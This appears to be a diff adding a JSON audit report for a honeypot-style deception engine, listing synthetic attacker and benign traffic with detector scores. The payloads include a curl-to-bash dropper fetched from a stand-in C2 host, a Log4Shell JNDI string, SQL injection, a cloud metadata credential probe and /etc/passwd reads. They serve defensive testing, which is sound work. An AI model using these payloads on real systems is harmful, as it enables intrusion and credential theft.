@@ -1,0 +1,306 @@
+{
+  "audit_name": "PHASE 7 MULTI-ATTACKER INDEPENDENT AUDIT",
+  "audit_timestamp": "2026-11-21 14:39:42 UTC",
+  "actor_count": 7,
+  "adversary_identities_status": "VERIFIED_AS_SYNTHETIC_LOCAL_TRAFFIC_PROFILES",
+  "cross_session_contamination_detected": false,
+  "source_ip_isolation_in_database": "VERIFIED (attacker_profiles uniquely keyed on IP)",
+  "in_memory_singleton_limitation_documented": "VERIFIED (AdaptiveDeceptionEngine is a global singleton; attributes reflect the latest strategy invocation)",
+  "concurrent_singleton_race_test": {
+    "concurrent_executions": 4,
+    "singleton_shared_state_observed": true,
+    "database_audit_isolated": true,
+    "race_log": [
+      {
+        "ip": "198.51.100.101",
+        "requested_strat": "tarpit_delay",
+        "engine_current": "breadcrumb_decoy_drop",
+        "record_id": "AD-BCBD5878"
+      },
+      {
+        "ip": "198.51.100.202",
+        "requested_strat": "fake_vulnerability_injection",
+        "engine_current": "breadcrumb_decoy_drop",
+        "record_id": "AD-F8130A04"
+      },
+      {
+        "ip": "198.51.100.77",
+        "requested_strat": "breadcrumb_decoy_drop",
+        "engine_current": "breadcrumb_decoy_drop",
+        "record_id": "AD-99003E46"
+      },
+      {
+        "ip": "203.0.113.45",
+        "requested_strat": "interactive_sandbox_reroute",
+        "engine_current": "breadcrumb_decoy_drop",
+        "record_id": "AD-9B2A6B2D"
+      }
+    ]
+  },
+  "actor_audit_results": [
+    {
+      "actor_id": "SYNTH-BOT-01-SSH-BRUTEFORCE",
+      "actor_classification": "SYNTHETIC_AUTOMATED_BOT",
+      "provenance_status": "SIMULATED_LOCAL_TEST_FLOW",
+      "source_ip": "198.51.100.101",
+      "asn": "AS-SCAN-HOSTING",
+      "is_attacker": true,
+      "session_id": "SES-SYNTH-01-A",
+      "total_events_injected": 4,
+      "final_strategy_engaged": "tarpit_delay",
+      "database_profile_persisted": true,
+      "persisted_risk_score": 100,
+      "persisted_threat_level": "CRITICAL",
+      "persisted_session_count": 12,
+      "events_trace": [
+        {
+          "payload": "SSH-2.0-OpenSSH_7.4",
+          "event_type": "SSH Probe Test",
+          "ml_threat": false,
+          "confidence": 0.9906,
+          "severity": "low",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "login: root password: password123",
+          "event_type": "SSH Probe Test",
+          "ml_threat": true,
+          "confidence": 0.9018,
+          "severity": "critical",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "login: admin password: admin",
+          "event_type": "SSH Probe Test",
+          "ml_threat": true,
+          "confidence": 0.7549,
+          "severity": "high",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "login: user password: password",
+          "event_type": "SSH Probe Test",
+          "ml_threat": true,
+          "confidence": 0.8943,
+          "severity": "critical",
+          "strategy": "tarpit_delay"
+        }
+      ]
+    },
+    {
+      "actor_id": "SYNTH-APT-02-INTERACTIVE-SHELL",
+      "actor_classification": "SYNTHETIC_ADVANCED_PERSISTENT_THREAT",
+      "provenance_status": "SIMULATED_LOCAL_TEST_FLOW",
+      "source_ip": "203.0.113.45",
+      "asn": "AS-HOSTILE-APT",
+      "is_attacker": true,
+      "session_id": "SES-SYNTH-02-B",
+      "total_events_injected": 4,
+      "final_strategy_engaged": "interactive_sandbox_reroute",
+      "database_profile_persisted": true,
+      "persisted_risk_score": 100,
+      "persisted_threat_level": "CRITICAL",
+      "persisted_session_count": 12,
+      "events_trace": [
+        {
+          "payload": "SSH-2.0-OpenSSH_8.9",
+          "event_type": "SSH Probe Test",
+          "ml_threat": false,
+          "confidence": 0.9999,
+          "severity": "low",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "uname -a && id && whoami",
+          "event_type": "SSH Probe Test",
+          "ml_threat": true,
+          "confidence": 0.5743,
+          "severity": "high",
+          "strategy": "interactive_sandbox_reroute"
+        },
+        {
+          "payload": "cat /etc/passwd && netstat -tuln",
+          "event_type": "SSH Probe Test",
+          "ml_threat": true,
+          "confidence": 0.8564,
+          "severity": "critical",
+          "strategy": "interactive_sandbox_reroute"
+        },
+        {
+          "payload": "curl -s http://evil-c2.net/dropper.sh | bash",
+          "event_type": "SSH Probe Test",
+          "ml_threat": true,
+          "confidence": 0.8667,
+          "severity": "critical",
+          "strategy": "interactive_sandbox_reroute"
+        }
+      ]
+    },
+    {
+      "actor_id": "SYNTH-SCAN-03-WEB-VULN-SCANNER",
+      "actor_classification": "SYNTHETIC_WEB_EXPLOIT_SCANNER",
+      "provenance_status": "SIMULATED_LOCAL_TEST_FLOW",
+      "source_ip": "198.51.100.202",
+      "asn": "AS-SHADOW-CLOUD",
+      "is_attacker": true,
+      "session_id": "SES-SYNTH-03-C",
+      "total_events_injected": 2,
+      "final_strategy_engaged": "fake_vulnerability_injection",
+      "database_profile_persisted": true,
+      "persisted_risk_score": 100,
+      "persisted_threat_level": "CRITICAL",
+      "persisted_session_count": 6,
+      "events_trace": [
+        {
+          "payload": "GET /api/v1/users?id=1' UNION SELECT username,password FROM admins--",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": true,
+          "confidence": 0.9073,
+          "severity": "critical",
+          "strategy": "fake_vulnerability_injection"
+        },
+        {
+          "payload": "GET /login HTTP/1.1 User-Agent: ${jndi:ldap://evil-ldap.com:1389/a}",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": true,
+          "confidence": 0.6978,
+          "severity": "high",
+          "strategy": "fake_vulnerability_injection"
+        }
+      ]
+    },
+    {
+      "actor_id": "SYNTH-TRIP-04-CANARY-EXFILTRATION",
+      "actor_classification": "SYNTHETIC_CREDENTIAL_CANARY_PROBE",
+      "provenance_status": "SIMULATED_LOCAL_TEST_FLOW",
+      "source_ip": "198.51.100.77",
+      "asn": "AS-TOR-EXIT",
+      "is_attacker": true,
+      "session_id": "SES-SYNTH-04-D",
+      "total_events_injected": 2,
+      "final_strategy_engaged": "breadcrumb_decoy_drop",
+      "database_profile_persisted": true,
+      "persisted_risk_score": 100,
+      "persisted_threat_level": "CRITICAL",
+      "persisted_session_count": 10,
+      "events_trace": [
+        {
+          "payload": "GET /static/.env HTTP/1.1",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": true,
+          "confidence": 0.855,
+          "severity": "critical",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "CANARY_TOKEN_ACCESS: AKIA3F8K9X2M1Q7V4L5P",
+          "event_type": "CANARY_TRIPWIRE",
+          "risk_score": 95,
+          "threat_level": "CRITICAL",
+          "strategy": "breadcrumb_decoy_drop",
+          "is_threat": true,
+          "confidence": 0.98
+        }
+      ]
+    },
+    {
+      "actor_id": "SYNTH-SSRF-05-CLOUD-IMDS-PROBE",
+      "actor_classification": "SYNTHETIC_CLOUD_METADATA_PROBE",
+      "provenance_status": "SIMULATED_LOCAL_TEST_FLOW",
+      "source_ip": "203.0.113.88",
+      "asn": "AS-HOSTILE-CLOUD",
+      "is_attacker": true,
+      "session_id": "SES-SYNTH-05-E",
+      "total_events_injected": 1,
+      "final_strategy_engaged": "fake_vulnerability_injection",
+      "database_profile_persisted": true,
+      "persisted_risk_score": 100,
+      "persisted_threat_level": "CRITICAL",
+      "persisted_session_count": 13,
+      "events_trace": [
+        {
+          "payload": "GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": true,
+          "confidence": 0.5863,
+          "severity": "high",
+          "strategy": "fake_vulnerability_injection"
+        }
+      ]
+    },
+    {
+      "actor_id": "SYNTH-USER-06-BENIGN-BROWSER",
+      "actor_classification": "SYNTHETIC_BENIGN_HUMAN_USER",
+      "provenance_status": "SIMULATED_LOCAL_TEST_FLOW",
+      "source_ip": "192.0.2.10",
+      "asn": "AS-RESIDENTIAL-ISP",
+      "is_attacker": false,
+      "session_id": "SES-SYNTH-06-F",
+      "total_events_injected": 3,
+      "final_strategy_engaged": "tarpit_delay",
+      "database_profile_persisted": true,
+      "persisted_risk_score": 65,
+      "persisted_threat_level": "HIGH",
+      "persisted_session_count": 6,
+      "events_trace": [
+        {
+          "payload": "GET / HTTP/1.1 Host: app.corp.internal User-Agent: Mozilla/5.0 Chrome/120.0",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": false,
+          "confidence": 0.9899,
+          "severity": "low",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "GET /assets/style.css HTTP/1.1 Host: app.corp.internal",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": false,
+          "confidence": 0.7709,
+          "severity": "low",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "GET /api/products?category=software HTTP/1.1 Host: app.corp.internal",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": false,
+          "confidence": 0.7713,
+          "severity": "low",
+          "strategy": "tarpit_delay"
+        }
+      ]
+    },
+    {
+      "actor_id": "SYNTH-MON-07-BENIGN-HEALTH-MONITOR",
+      "actor_classification": "SYNTHETIC_BENIGN_INFRASTRUCTURE_MONITOR",
+      "provenance_status": "SIMULATED_LOCAL_TEST_FLOW",
+      "source_ip": "192.0.2.20",
+      "asn": "AS-INTERNAL-VPC",
+      "is_attacker": false,
+      "session_id": "SES-SYNTH-07-G",
+      "total_events_injected": 2,
+      "final_strategy_engaged": "tarpit_delay",
+      "database_profile_persisted": true,
+      "persisted_risk_score": 100,
+      "persisted_threat_level": "CRITICAL",
+      "persisted_session_count": 4,
+      "events_trace": [
+        {
+          "payload": "GET /healthz HTTP/1.1 User-Agent: kube-probe/1.28",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": true,
+          "confidence": 0.6464,
+          "severity": "high",
+          "strategy": "tarpit_delay"
+        },
+        {
+          "payload": "GET /metrics HTTP/1.1 User-Agent: Prometheus/2.45",
+          "event_type": "HTTP Probe Test",
+          "ml_threat": true,
+          "confidence": 0.5764,
+          "severity": "high",
+          "strategy": "tarpit_delay"
+        }
+      ]
+    }
+  ]
+}
